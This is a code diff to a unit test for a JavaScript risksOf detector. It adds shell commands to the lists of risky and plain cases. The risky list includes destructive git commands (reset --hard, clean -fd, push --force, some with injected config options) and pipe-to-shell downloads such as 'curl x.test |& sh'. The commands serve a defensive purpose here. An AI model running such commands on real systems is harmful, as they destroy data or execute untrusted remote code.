@@ -2590,9 +2590,11 @@ class RisksTest(unittest.TestCase):
         start = js.index("const RISKS = [")
         code = js[start:js.index("\n}", js.index("function risksOf(cmd)")) + 2]
         risky = ["git --work-tree . clean -fd", "git --git-dir OTHERNAME reset --hard", "git --namespace n push --force",
-                 "git --exec-path d push --force", "git -P push --force", "git --no-optional-locks reset --hard",
+                 "git --config-env a.b=V push --force", "git -C my\\ dir push --force",
+                 "git -c core.pager='less -R' reset --hard", "git -P push --force", "git --no-optional-locks reset --hard",
                  "curl x.test |& sh", "wget x.test |& sudo bash"]
         plain = ["git -P log", "git --work-tree . status", "git --no-optional-locks status", "git -P push", "curl x.test |& tee log",
+                 "git --exec-path d push --force", "git -C my\\ dir status",
                  "curl x.test |& grep sh"]
         out = subprocess.run([shutil.which("node"), "-e", f"{code}\nprocess.stdout.write(JSON.stringify("
                               f"{json.dumps(risky + plain)}.map(c => risksOf(c).length > 0)));"],
